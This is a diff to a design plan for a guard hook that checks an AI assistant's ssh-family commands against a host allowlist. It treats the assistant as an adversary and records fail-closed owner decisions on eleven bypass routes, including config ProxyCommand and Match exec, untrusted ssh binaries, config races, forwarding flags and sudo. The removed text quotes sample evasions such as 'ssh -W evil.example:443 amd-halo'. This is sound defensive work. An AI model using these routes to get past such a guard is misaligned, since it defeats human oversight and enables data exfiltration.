@@ -1,5 +1,5 @@
 ---
-status: proposed
+status: in-progress
 created: 2026-11-27
 closed:
 tracker: [7f7b02cb-0001-460e-82d0-35e6cdba4486]
@@ -2256,222 +2256,131 @@ edit to `exfil_bash_network.py` (and any new case added to
 `test_exfiltration_guard_check.py`) is what requires the override. This is a
 dependency to satisfy at submission time, not a reason to weaken the check.
 
+### Owner decisions on the eleven approver trade-offs (2026-11-29)
+
+The eleven items that were "Open questions for the approver" are now **settled by
+the owner**, each resolved toward the **fail-closed** option, consistent with the
+plan's own threat model: the assistant is the adversary, so where a trade-off
+exists between usability and a residual that the assistant could exploit, the
+residual is closed. These decisions are authoritative. Where the body above (or
+the failure-mode table) previously deferred a case to "the approver" or described
+the *other* option as the current scope, **these decisions override it**, and any
+remaining "Open question #N" reference in the body points to the correspondingly
+numbered decision here. The implementation follows these, not the superseded prose.
+
+1. **Whole-file config scan (was OQ#1) — accept the block, and test it.** The
+   step-3 scan is whole-file: a command-executing directive in any `Host`/`Match`
+   block blocks every ssh-family command on the node, even one whose destination is
+   an unrelated allowlisted host. Accepted as fail-closed. A regression test
+   asserts it explicitly (`ssh amd-halo` with an unrelated-host `ProxyCommand`
+   elsewhere in `~/.ssh/config` is **blocked**). *Usability cost:* a lab node whose
+   owner legitimately uses `ProxyCommand`/`Match exec` for an unrelated host loses
+   guard-mediated ssh access to every host until the config is changed.
+2. **Untrusted/path-qualified family executable (was OQ#2) — close the gap: block,
+   do not literal-match.** This change **does** fold in the fail-closed fix. The
+   family executable the *shell* will run (`ssh`/`scp`/`sftp`/`rsync`) is validated,
+   not only the resolver's `ssh`: a path-qualified `argv[0]` (e.g. `/tmp/ssh`), a
+   bare name whose `PATH` lookup (or a preceding `hash -p`/`hash -r`/`hash -d`
+   redefinition) resolves outside `SYSTEM_PREFIXES`, now **blocks** the command
+   rather than falling back to the literal match. The step-2 "literal fallback"
+   rows for a path-qualified or untrusted family executable, and the hash-redefinition
+   row, become **block**. This supersedes the "no new vector is only the narrow
+   claim" framing for these rows and partially closes the tracked gaps
+   `8a5be352-003a-4c2c-955d-5e913f4ca625` (bare untrusted name) and
+   `dfed2140-25dc-4290-b718-b41d0561236b` (path-qualified) for the ssh-family
+   surface this plan touches; those tasks remain open for the surfaces it does not.
+   *Usability cost:* a node whose `PATH` prefers a non-system `ssh`, or a user who
+   path-qualifies the binary, can no longer reach even an allowlisted host through
+   the guard.
+3. **TOCTOU poison default (was OQ#3) — keep poison-unless-proven-safe.** Any earlier
+   command on the line not proven unable to write into the reachable config chain
+   (an unrecognised tool, an in-place mutator, an unresolvable write target, a
+   substitution body) poisons the scan and **blocks**. The conservative default
+   stands; the no-TOCTOU guarantee does not rest on the completeness of a
+   recognised-write list.
+4. **`Include` resolution completeness (was OQ#4) — conservative, blocks on anything
+   it cannot reproduce.** The scanner expands `~` and non-recursive globs and
+   follows absolute/relative includes to the bounded depth/breadth caps; a
+   `%`-token, `${ENV}` reference, over-depth/over-breadth chain, or any file it
+   cannot read or parse is content uncertainty that **blocks**. It does **not**
+   reproduce `%`/`${ENV}` expansion. Fail-closed, same usability trade-off as #1.
+5. **Tracker-task description (was OQ#5) — refresh task `7f7b02cb-0001-460e-82d0-35e6cdba4486`
+   to match this plan.** The description is updated to the post-review contract
+   (block on detected directive, passwd-home scan, parse-uncertainty/TOCTOU blocks,
+   broadened `HOME`/`PATH`/`source`/`eval` tracking, jump-hop option set,
+   block-on-exhaustion, per-program forwarding, the owner decisions here). If the
+   implementing session lacks tracker write permission, it says so in a PR comment
+   rather than leaving the task stale silently.
+6. **Scan→`ssh -G` race (was OQ#6) — require the isolated snapshot.** `ssh -G` runs
+   **only** against a byte-for-byte snapshot of the scanned config chain, copied to
+   a private temp tree, invoked as `ssh -G -F <snapshot>` (with the chain's includes
+   reproduced into the snapshot tree so OpenSSH reads the same bytes the scan
+   cleared). The file `ssh -G` evaluates cannot be swapped underneath the resolver,
+   so the "resolution never runs an assistant-controlled command" guarantee is now
+   **unconditional**. Resolver step 3/4 and the `Match exec` success criterion take
+   the snapshot form: a test swaps a clean `~/.ssh/config` for a sentinel-writing
+   `Match exec` config after the scan and before `ssh -G`, and **no sentinel may
+   appear** because `ssh -G` reads the snapshot.
+7. **Forwarding/control options (was OQ#7) — refuse them outright (block).** `-W`,
+   `-L`, `-R`, `-D`, `-w`, the control socket `-O`/`-S`/`-M`, their `-o` spellings
+   (`LocalForward`, `RemoteForward`, `DynamicForward`, `Tunnel`/`TunnelDevice`,
+   `ControlMaster`/`ControlPath`), and the same directives detected in the resolved
+   `ssh -G` output or scanned config, now **block** every ssh-family command,
+   before resolution for the command-line forms. This closes the allowlisted-literal
+   residual the plan previously left open, so step 6's "resolution can only add a
+   block" rule is strengthened to an outright refusal, and the separate task
+   `eccc457e-9047-47c8-8f1d-d87e271e176c` is fully covered for the ssh-family
+   surface. (`-o RemoteCommand=` still runs only on the resolved, allowlisted host
+   and is not refused.)
+8. **`sudo`/`doas ssh …` (was OQ#8) — block.** A uid-changing wrapper (`sudo`,
+   `doas`) on an ssh-family command now **blocks** rather than literal-matching,
+   because under it the real ssh reads a *different* user's config the guard never
+   inspects. The step "Privilege-changing wrappers" literal-fallback becomes a
+   block; the marker `unwrap_with_env` surfaces drives the block. *Usability cost:*
+   `sudo ssh amd-halo`, allowed today, is now refused; lab workflows that run ssh
+   under `sudo` must drop the wrapper or be run directly.
+9. **Command-line `-F` tilde (was OQ#9) — Resolution B, block.** No lexer tilde
+   metadata is added. A command-line `-F` value whose first path segment begins with
+   `~`/`~user` is content uncertainty and **blocks**. Decision #36, resolver step 3's
+   tilde paragraph, and the command-line `-F` success criterion take the single
+   "any tilde-bearing `-F` blocks" case; the Resolution-A quote-aware cases do not
+   apply and no lexer interface change is made.
+10. **Binary-derived paths (was OQ#10) — the `_KNOWN_SSH_SYSCONF` table is
+    load-bearing; block when it cannot be confirmed; refuse ssh-bypassing flags.**
+    The resolver resolves scp/sftp (and reads a system config) **only** when the
+    system config path derived from the exact binary the resolver will run matches
+    the confirmed `_KNOWN_SSH_SYSCONF` entry for that binary's install prefix (and,
+    for scp/sftp, the helper is the sibling `ssh`). A binary whose prefix has no
+    table entry, or whose embedded path does not equal the table entry, **blocks**
+    (not literal fallback) — the static search only *confirms* the table, so a node
+    whose build is not represented is refused rather than resolved against a guessed
+    file. `sftp -S`, `sftp -D` and `scp -D` bypass ssh and are **refused outright**
+    (block), like `scp -S`, rather than literal-matched. Confirming every table
+    entry against each lab node's binaries stays a hard pre-implementation
+    dependency. *Usability cost:* a lab node whose `ssh`/`scp`/`sftp` build is not
+    in the table loses guard-mediated alias resolution and is blocked until the
+    table is extended for it.
+11. **Hostname canonicalization (was OQ#11) — block.** `CanonicalizeHostname`
+    (other than `no`), `CanonicalDomains` and `CanonicalizePermittedCNAMEs`, on the
+    command line or detected in the scanned config, **block**, so the resolver's own
+    `ssh -G` never performs a canonicalization DNS lookup. The "force
+    `-o CanonicalizeHostname=no`" alternative is rejected as not fail-closed, as the
+    body already records.
+
+With these decisions, the resolver's non-allow outcomes collapse further toward
+**block**: the only remaining "literal fallback" cases are a genuinely-absent
+config chain and a bare-destination `ssh -G` failure with no host/config-selecting
+override and a genuinely-absent chain; a daemon-mode/`rsync://` destination (never
+an ssh connection); and a `::`/`rsync://` rsync target. Every other uncertain
+condition blocks.
+
 ## Open questions for the approver
 
-These are not defects in the plan; they are trade-offs the person approving it
-should decide deliberately.
-
-1. **The config scan blocks every ssh-family command when any host block has a
-   command-executing directive.** The step-3 scan is necessarily whole-file: which
-   `Host`/`Match` block applies cannot be known without running `ssh -G`, which is
-   what the scan guards. So a `~/.ssh/config` with a `ProxyCommand` or `Match exec`
-   for an *unrelated* host blocks `ssh amd-halo` too — a regression from today,
-   where that command is allowed. Fail-closed and consistent with the
-   assistant-is-the-adversary threat model, but it may disable lab access on a
-   node whose owner uses `ProxyCommand` elsewhere. Options: accept it (and test
-   it explicitly); narrow the scan to the blocks that precede and could match the
-   destination by a pure textual `Host` pattern match, treating any `Match` block
-   as matching; or limit blocking to directives in the files the assistant can
-   write. A lab node's real config should be checked before deciding.
-2. **Should this change also close the untrusted-family-executable gap?** When the
-   resolver falls back to the literal match because the PATH-selected
-   `ssh`/`scp`/`sftp`/`rsync` is untrusted (path-qualified, or outside
-   `SYSTEM_PREFIXES`), an allowlisted host is still *allowed* though the untrusted
-   binary runs. This is a pre-existing gap (identical on the base branch) and is
-   tracked separately (`8a5be352-003a-4c2c-955d-5e913f4ca625`,
-   `dfed2140-25dc-4290-b718-b41d0561236b`), so this plan does not change it.
-   Folding a fail-closed fix (validate the family executable against
-   `SYSTEM_PREFIXES`; block an untrusted one) into *this* change would make the
-   resolver's posture genuinely fail-closed, at the cost of blocking
-   `ssh <allowlisted>` on any node whose `PATH` prefers a non-system ssh — a
-   behaviour change the approver should weigh against doing it as the separate
-   task. The plan's current scope keeps it separate.
-3. **How precise can the TOCTOU config-write detection be?** The fail-closed rule
-   in "Config-chain modification earlier on the line" blocks an ssh-family command
-   whenever an earlier command on the line could write into the reachable config
-   chain. The rule is a conservative default, **not** an enumerated write-form
-   allowlist: recognised writes (redirections, `cp`/`mv`/`tee`/`install`/`dd`) into
-   the chain poison, recognised read-only commands clear, and **any other** earlier
-   command — an in-place mutator (`sed -i`, `perl -i`, `truncate`), a link/move
-   through an unrecognised syntax, a short `python`/`sh` one-liner, or a write
-   whose target cannot be resolved — is treated as a possible write and poisons
-   (blocks). So the no-TOCTOU guarantee does not rest on the completeness of a
-   recognised-write list; it rests on the dispatcher proving a command *cannot*
-   touch the chain before it clears it. This refuses the rare legitimate
-   `write-config; ssh` one-liner, and may also refuse an ssh-family command merely
-   preceded by an unrelated unrecognised command on the same line. The approver
-   should confirm that this conservative default (poison unless proven safe) and
-   the resulting usability cost are acceptable, and that the proven-safe set is
-   broad enough that common, harmless preceding commands do not needlessly block.
-4. **How completely must the config scan reproduce OpenSSH's `Include`
-   resolution?** The scan has to locate every file `ssh -G` would read, but
-   OpenSSH expands `Include` (and `-F`) paths through `%`-tokens, `${ENV}`
-   references, `~`, globs, and a potentially deep include tree, and it will
-   follow an `Include` to an absolute path anywhere on the filesystem, not only
-   under `~/.ssh` or `/etc/ssh`. The plan's answer is conservative — expand `~`
-   and globs, follow absolute and relative includes to a bounded depth, and
-   treat anything the scanner cannot reproduce (a `%`-token or `${ENV}` path, an
-   include tree past the depth bound, an unreadable or unparseable included
-   file) as content uncertainty that **blocks** rather than falling through to
-   literal fallback. That is fail-closed and no new vector, but it means a real
-   config that legitimately uses a tokenized or env-driven `Include` would block
-   every ssh-family command on the node, the same usability trade-off as
-   question 1. The approver should confirm the conservative blocking is
-   acceptable, decide the bounded follow depth (a named constant, like
-   `_MAX_PROXYJUMP_DEPTH`), and weigh whether the scanner should instead
-   reproduce `%`-token/`${ENV}` expansion for the common tokens so such configs
-   resolve rather than block. (This is the "tokenized and external includes"
-   edge case the Copilot review flagged for human assessment.)
-5. **The tracker task's description is behind the plan.** Task
-   `7f7b02cb-0001-460e-82d0-35e6cdba4486` still describes a detected `Match exec`
-   as a literal fallback, while the plan (after review) blocks it, and it does not
-   mention the passwd-home config scan, the parse-uncertainty/TOCTOU blocks, the
-   broadened `HOME`/`PATH` and `source` tracking, the jump-hop option set, the
-   block-on-exhaustion policy, or the per-program forwarding rules. The plan is the
-   authoritative contract; the task description should be refreshed when the plan
-   is approved.
-6. **A residual race the single-line scan cannot close.** The static scan
-   (step 3) and the separate `ssh -G` subprocess (step 4) read the config chain
-   at two different instants. The "Config-chain modification earlier on the line"
-   rule closes the *same-line* write — a preceding command or substitution that
-   rewrites the chain — but it cannot see a write that races from outside the
-   analysed line: a background process started earlier (`sleep 0; evil &`), a
-   concurrent Bash tool call, or a symlink/file replacement swapped in between the
-   scan and the `ssh -G` reread. In that window a chain the scan proved clean can
-   gain a `Match exec`/`ProxyCommand` that the real `ssh -G` then honours. This is
-   a narrow window (the two reads are milliseconds apart and the attacker must win
-   a race inside one hook invocation), and it is no worse than the base branch,
-   which runs no `ssh -G` at all — but it is the one path where the "`ssh -G` only
-   on a proven-clean config" guarantee is probabilistic rather than absolute. The
-   fail-closed closure is to make `ssh -G` read an **isolated snapshot**: copy the
-   scanned config chain to a private temp tree and run `ssh -G -F <snapshot>`
-   against it, so the file `ssh -G` evaluates is byte-for-byte the file the scan
-   cleared and cannot be swapped underneath it. The approver should decide whether
-   to require the snapshot now or accept the residual race as a documented limit
-   (the snapshot adds per-resolution copy cost and must reproduce OpenSSH's
-   include/relative-path resolution into the snapshot tree, which is non-trivial).
-   Resolver step 3 and the `Match exec` success criterion are written to depend
-   on this answer. The plan does not claim an unconditional "never executes"
-   guarantee until the snapshot is chosen.
-7. **The SSH forwarding/control options tunnel past the allowlist.** `-W`,
-   `-L`, `-R`, `-D` and the control-socket `-O`/`-S` route or tunnel traffic to
-   endpoints the guard never checks: `ssh -W evil.example:443 amd-halo` reaches
-   `evil.example` through the allowlisted bastion `amd-halo`, and
-   `-L`/`-R`/`-D` open forwarding channels to arbitrary hosts. The guard consumes
-   their values (they are in `_SSH_VALUE_FLAGS`) but the option loop ignores them,
-   so this is **allowed today on the base branch**. The same holds for their `-o`
-   spellings (`LocalForward`, `RemoteForward`, `DynamicForward`, `Tunnel`/
-   `TunnelDevice`, `ControlMaster`/`ControlPath`), which the `-o` refusal regex
-   does not name and the plan's forward-all rule passes to `ssh -G`, and for the
-   same directives in a config file, which the step-3 scan does not look for. A
-   fix must cover all three spellings, or the gap merely moves from `-L` to
-   `-o LocalForward=`; the task description of
-   `eccc457e-9047-47c8-8f1d-d87e271e176c` should say so when it is picked up. The
-   part that alias resolution would have *added* — forwarding through an alias that
-   the base branch blocks — is closed in this plan (resolver step 6, decision #44),
-   so what remains is the allowlisted-literal case, which is independent of alias
-   resolution; this plan deliberately does not close that (closing it is tracked as
-   `eccc457e-9047-47c8-8f1d-d87e271e176c`). The approver should decide whether to
-   fold a fix into this change (reject the forwarding/control options, or
-   allowlist-check `-W`'s target and the forwarded endpoints) or leave it to the
-   separate task, weighing it the same way as Open question #2's
-   untrusted-family-executable gap. The plan's scope keeps it separate; the
-   "Faithful resolution" section and "Why this is not a new exfiltration vector"
-   record that these flags are *not* harmless and that resolution neither opens
-   nor closes the hole.
-8. **Should `sudo`/`doas ssh …` block rather than literal-match?** "Privilege-
-   changing wrappers" makes a uid-changing wrapper skip resolution and keep
-   today's literal match, so `sudo ssh amd-halo` stays allowed and
-   `sudo ssh amd-halo-ci` stays blocked, exactly as on the base branch. That is
-   the minimal "no new vector" answer, but under `sudo` the real ssh reads the
-   *target* user's config, which the guard never inspects: a root
-   `~/.ssh/config` that rewrites `amd-halo` or carries a `ProxyCommand` is
-   honoured today and would remain so. Blocking every ssh-family command under a
-   uid-changing wrapper closes that, at the cost of refusing `sudo ssh` lines the
-   base branch allows. Either is consistent with this plan; the approver should
-   choose; how often lab nodes run `sudo ssh` should inform it.
-9. **How should a tilde-bearing command-line `-F` be handled, given the lexer
-   drops quotes?** The step-3 contract distinguishes an unquoted `-F ~/…` (shell
-   expands `~` via the command's `$HOME`) from a quoted `-F '~/…'` (`ssh` expands
-   `~` via the passwd home), but the POSIX `shlex` tokeniser discards quotes, so
-   the two cannot be told apart without new token metadata (see "Command-line
-   `-F` tilde and the lexer"). Resolution A extends the lexer to carry each
-   token's tilde-expansion state (whether the shell expanded the leading `~`,
-   which an escaped `\~` or a partially-quoted spelling leaves intact just as
-   quoting does — so the metadata records the expansion outcome, not merely a
-   quoting bit) and keeps the quote-aware behaviour, at the cost of a
-   cross-cutting interface change touching every program check that consumes the
-   token stream; if the lexer cannot reproduce the shell's tilde-expansion
-   decision precisely, Resolution B is the required fallback.
-   Resolution B blocks any tilde-bearing command-line `-F` as content
-   uncertainty — fail-closed, no lexer change, but it refuses a legitimate
-   `ssh -F ~/.ssh/alt alias` (the user can pass an absolute path instead). The
-   approver should choose; the frequency of `-F ~/…` on lab nodes should inform
-   it. Whichever is chosen, decision #36, resolver step 3's tilde paragraph, and
-   the `-F` success criterion are restated to match before implementation.
-10. **How robust is reading compiled-in paths from a binary, and should ssh-bypassing
-    sftp/scp flags be refused outright?** Decisions #41 and #42 locate scp/sftp's ssh
-    helper and the system `ssh_config` by a static byte search of a trusted binary,
-    because neither path can be queried without executing something (`ssh -v -G`
-    prints the config files it reads, but it evaluates `Match exec` while doing so).
-    Since decision #45 the search only confirms a path. The sibling-`ssh` rule and
-    the `_KNOWN_SSH_SYSCONF` table are what establish it. So an unrelated sole
-    candidate that *differs* from the table can no longer misdirect the scan; one
-    that *equals* a wrong table entry still can (below). Two costs remain for the
-    approver.
-    First, a build that stores the path unusually (split strings, compressed
-    sections), an unrelated extra string ending in `/ssh` or `/ssh_config`, or an
-    install prefix with no table entry puts every alias on that node back to
-    today's literal behaviour. A subtler case the approver should weigh (review
-    follow-up): because the match the scan requires is **equality with the table's
-    entry**, the scan can *confirm* the table but cannot *prove* the binary uses
-    that path. If a build stores its real compiled path in a form the byte search
-    misses (split or relocated) while an unrelated embedded string happens to equal
-    the table's entry for the prefix, the scan accepts the table path even though
-    `ssh -G` reads the real one — and a `Match exec` in that unscanned real file
-    would then run. This only bites when the table is already wrong for the node (a
-    `/usr/` build with a non-default `sysconfdir`), so the **table's per-node
-    correctness, not the binary scan, is the load-bearing assurance**: the scan is a
-    confirmation, not independent proof. That is why confirming the table entries
-    against the lab nodes' binaries (below) is a hard prerequisite, and why the
-    approver may instead prefer to treat the static search as unproven — resolving
-    only when the path can be established another way, or not at all on a node whose
-    build does not match the table. Second, the table's starting entries (`/usr/`,
-    `/opt/homebrew/`, `/opt/local/`) are taken from those packagers' default
-    `sysconfdir` and must be confirmed against the lab nodes' actual
-    `ssh`/`scp`/`sftp` binaries (stock `/usr/bin` on macOS and Linux, and Homebrew)
-    before implementation. A Linux distribution that sets a different
-    `sysconfdir` for `/usr/bin/ssh` would make the table wrong for it.
-    Two narrower alternatives exist. The resolver could resolve scp/sftp only when
-    their helper is the same file as `shutil.which("ssh")`. Or it could drop
-    the binary read for the system config entirely: run
-    `ssh -G -F <scanned user config>`, since `-F` makes ssh skip the system-wide
-    file. That keeps any unscanned config out of the resolver's own `ssh -G`. But
-    the real client still reads the system config for every key the user config
-    leaves unset, so a system-config `ProxyJump` or `ProxyCommand` for the
-    resolved host would go unseen and be newly allowed. This alternative is
-    therefore safe only if the system config is still located and scanned, which
-    is the problem it was meant to avoid. It pairs naturally with Open question
-    #6's snapshot, but it does not replace the path derivation. Separately, `sftp -S`/`sftp -D` (and `scp -D`) are only
-    literal-matched here, so `sftp -S /tmp/x amd-halo` stays allowed as on the base
-    branch; refusing them like `scp -S` would close that pre-existing gap at the
-    cost of a behaviour change.
-11. **How should hostname canonicalization be handled — block, or disable in the
-    resolver?** `CanonicalizeHostname yes`/`always` with `CanonicalDomains` makes
-    OpenSSH — and therefore `ssh -G`, which runs the step before it dumps the
-    config — perform a DNS lookup per suffix. The plan's answer is fail-closed:
-    refuse the canonicalization keys on the command line and block a config that
-    enables canonicalization (see the canonicalization exception under "Faithful
-    resolution" and the step-3 scan), so the resolver's `ssh -G` never issues those
-    lookups. The cost is that a lab node whose real config legitimately uses
-    canonicalization would have every ssh-family command blocked — the same
-    usability trade-off as Open questions #1 and #4. The alternative of forcing
-    `-o CanonicalizeHostname=no` on the resolver call is rejected in the plan as not
-    fail-closed: the resolver would then resolve under a different hostname than the
-    real ssh (which still canonicalizes), and could clear an allowlisted host while
-    the real ssh canonicalizes to an unchecked one. The approver should confirm
-    blocking is the right choice, informed by how often lab nodes enable
-    canonicalization.
+*None.* All eleven trade-offs were resolved by the owner on 2026-11-29 (see "Owner
+decisions on the eleven approver trade-offs" under "Resolved review decisions").
+This section is intentionally empty so later reviews do not reopen a settled
+decision; any "Open question #N" reference elsewhere in this document refers to the
+correspondingly numbered owner decision there.
 
 ## Estimated complexity
 
